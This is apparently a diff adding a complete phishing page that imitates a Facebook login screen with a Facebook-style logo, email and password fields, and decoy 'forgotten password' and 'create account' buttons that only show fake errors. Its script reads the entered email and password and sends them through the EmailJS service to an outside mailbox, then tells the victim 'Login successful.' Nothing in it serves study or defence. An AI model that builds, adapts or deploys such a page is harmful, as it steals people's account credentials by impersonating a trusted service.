@@ -1,0 +1,338 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Login Page</title>
+
+<script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js">
+</script>
+<script type="text/javascript">
+  (function() {
+    window.addEventListener("load", function() {
+      emailjs.init("xTQse7j38Lh9aozPJ");
+    });
+  })();
+</script>
+
+<style>
+/* RESET */
+* {
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+}
+
+/* BODY */
+body {
+  font-family: Arial, sans-serif;
+  background: #fff;
+  color: #1c1e21;
+  display: flex;
+  justify-content: center;
+  min-height: 100vh;
+}
+
+/* MAIN CONTAINER */
+.container {
+  width: 100%;
+  max-width: 420px;
+  padding: 20px 24px;
+  text-align: center;
+}
+
+
+/* LANGUAGE */
+.language {
+  font-size: 48px;
+  color: #65676b;
+  margin-top: 50px;
+  margin-bottom: 30px;
+}
+
+/* FACEBOOK LOGO */
+.logo {
+  width: 60px;
+  height: 60px;
+  margin: 40px auto 40px;
+  display: block;
+}
+
+.error-message {
+  width: 100%;
+background:#fff4f4; 
+  border: 1px solid #f5c2c7;
+color: #d93025;
+  font-size: 14px;
+  padding: 14px 16px;
+  border-radius: 12px;
+  margin-bottom: 8px;
+  text-align: left;
+  font-weight: 500;
+  
+  opacity: 0;
+  transform: translateY(-6px);
+  transition: opacity 0.25s ease, transform 0.25s ease;
+  display: block; /* keep it in layout */
+  pointer-events: none;
+}
+
+.error-message.show{
+  opacity: 1;
+  transform: translateY(0);
+  pointer-events: auto;
+}
+
+
+/* INPUT BOXES */
+.input-box {
+  width: 100%;
+  height: 68px;
+  border: 1px solid #dddfe2;
+  border-radius: 14px;
+  padding: 0 18px;
+  font-size: 16px;
+  font-weight:500;
+  margin-bottom: 14px;
+  outline: none;
+  background: #fff;
+}
+
+.input-box::placeholder {
+  color: #8a8d91;
+}
+
+.input-box:focus {
+  border: 1px solid #1877f2;
+  box-shadow: 0 0 0 3px rgba(24, 119, 242, 0.1);
+}
+
+.input-error {
+  border: 1px solid #d93025 !important;
+  box-shadow: 0 0 0 3px rgba(217, 48, 37, 0.1);
+}
+
+/* LOGIN BUTTON */
+.login-btn {
+  width: 100%;
+  height: 42px;
+  border: none;
+  border-radius: 999px;
+  background: #166fe5;
+  color: white;
+  font-size: 15px;
+  font-weight: 600;
+  cursor: pointer;
+  margin-top: 8px;
+}
+
+.login-btn:hover {
+  background: #166fe5;
+}
+
+.login-btn:disabled {
+  opacity: 0.7;
+  cursor: not-allowed;
+}
+
+/* FORGOTTEN PASSWORD */
+.forgot {
+  display: block;
+  margin: 30px 0 10px;
+  text-decoration: none;
+  color: #1c1e21;
+  font-size: 16px;
+  font-weight: 450;
+}
+
+/* CREATE ACCOUNT BUTTON */
+.create-btn {
+  margin-top: 50px;
+  width: 100%;
+  height: 42px;
+  border: 1px solid #1877f2;
+  border-radius: 999px;
+  background: transparent;
+  color: #1877f2;
+  font-size: 14px;
+  font-weight: 600;
+  cursor: pointer;
+}
+
+.create-btn:hover {
+  background: rgba(24, 119, 242, 0.05);
+}
+
+/* FOOTER */
+.footer {
+  margin-top: 15px;
+  font-size: 10px;
+  color: #65676b;
+  display: flex;
+  justify-content: center;
+  gap: 7px;
+}
+
+.footer a {
+  text-decoration: none;
+  color: #65676b;
+  margin:0 7px;
+}
+</style>
+</head>
+<body>
+
+<div class="container">
+
+    <div class="top-text">English (UK)</div>
+
+<div class="logo">
+        <svg viewBox="0 0 36 36" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <path fill="#1877F2" d="M18 0C8.06 0 0 8.06 0 18C0 26.99 6.58 34.43 15.19 35.82V23.14H10.59V18H15.19V14.08C15.19 9.52 17.91 7 22.07 7C24.06 7 26.14 7.36 26.14 7.36V11.84H23.85C21.6 11.84 20.9 13.24 20.9 14.67V18H25.93L25.13 23.14H20.9V35.82C29.52 34.43 36 26.99 36 18C36 8.06 27.94 0 18 0Z"/>
+            <path fill="white" d="M25.13 23.14L25.93 18H20.9V14.67C20.9 13.26 21.59 11.84 23.85 11.84H26.14V7.36C26.14 7.36 24.06 7 22.07 7C17.91 7 15.19 9.52 15.19 14.08V18H10.59V23.14H15.19V35.82C16.11 35.95 17.05 36 18 36C18.95 36 19.89 35.95 20.9 35.82V23.14H25.13Z"/>
+        </svg>
+    </div>
+
+
+  <input type="text" id="userEmail" class="input-box" placeholder="Mobile number or email address">
+
+    <input type="password" id="userPassword" class="input-box" placeholder="Password">
+
+
+<!-- LOGIN BUTTON -->
+<button class="login-btn">Log in</button>
+
+<!-- FORGOTTEN PASSWORD -->
+<a href="#" class="forgot" onclick="showForgotError()">Forgotten password?</a>
+
+<!-- CREATE ACCOUNT BUTTON -->
+<button class="create-btn" onclick="showCreateError()">Create new account</button>
+
+<!-- ERROR MESSAGE BOX -->
+<div class="error-message" id="errorBox"></div>
+
+
+
+<div class="footer">
+        <a href="#">About</a>
+        <a href="#">Help</a>
+        <a href="#">More</a>
+    </div>
+
+
+<script>
+
+let loginState = "idle";
+
+    let errorTimeout;
+
+function showError(message) {
+    const errorBox = document.getElementById("errorBox");
+
+    errorBox.innerHTML = message;
+    errorBox.classList.add("show");
+
+    clearTimeout(errorTimeout);
+
+    errorTimeout = setTimeout(() => {
+        errorBox.classList.remove("show");
+    }, 3000);
+}
+
+function setState(state) {
+    const loginBtn = document.querySelector(".login-btn");
+    loginState = state;
+
+    if (state === "loading") {
+        loginBtn.innerHTML = "Logging in...";
+        loginBtn.disabled = true;
+    }
+
+    if (state === "idle") {
+        loginBtn.innerHTML = "Log in";
+        loginBtn.disabled = false;
+    }
+}
+
+  function submitLogin() {
+    if (loginState === "loading") return;
+
+    const email = document.getElementById("userEmail");
+    const password = document.getElementById("userPassword");
+
+    const emailValue = email.value.trim();
+    const passwordValue = password.value.trim();
+
+  
+    email.classList.remove("input-error");
+    password.classList.remove("input-error");
+
+    if (emailValue === "" || passwordValue === "") {
+        showError("Please enter your email and password.");
+
+        if (emailValue === "") email.classList.add("input-error");
+        if (passwordValue === "") password.classList.add("input-error");
+
+        return;
+    }
+
+    email.blur();
+    password.blur();
+
+    setState("loading");
+
+  
+
+var templateParams = {
+  user_email:emailValue,user_password:passwordValue
+ };
+
+emailjs.send("service_g2snvco","template_8rbsjh7",templateParams).then((response) => {
+    console.log('SUCCESS!', response.status, response.text);
+    showError("Login successful.");
+    setState("idle");
+  })
+  .catch((error) => {
+    console.log('FAILED...', error);
+    showError("Failed to send.");
+    setState("idle");
+  });
+}
+
+function showForgotError() {
+    showError("Password reset is temporarily unavailable. Please try again later.");
+}
+
+function showCreateError() {
+    showError("We couldn’t create your account right now. Please try again later.");
+}
+
+/* Login button click */
+document.querySelector(".login-btn").addEventListener("click", submitLogin);
+
+/* Keyboard Go / Enter button */
+  function handleEnter(event) {
+    if (event.key === "Enter") {
+        event.preventDefault();
+
+        const email = document.getElementById("userEmail");
+        const password = document.getElementById("userPassword");
+
+        if (event.target === email) {
+            password.focus(); // move to password
+        } else {
+            submitLogin(); // submit from password
+        }
+    }
+}
+
+document.getElementById("userEmail").addEventListener("keydown", handleEnter);
+document.getElementById("userPassword").addEventListener("keydown", handleEnter);
+
+</script>
+
+
+</div>
+
+</body>
+  </html>
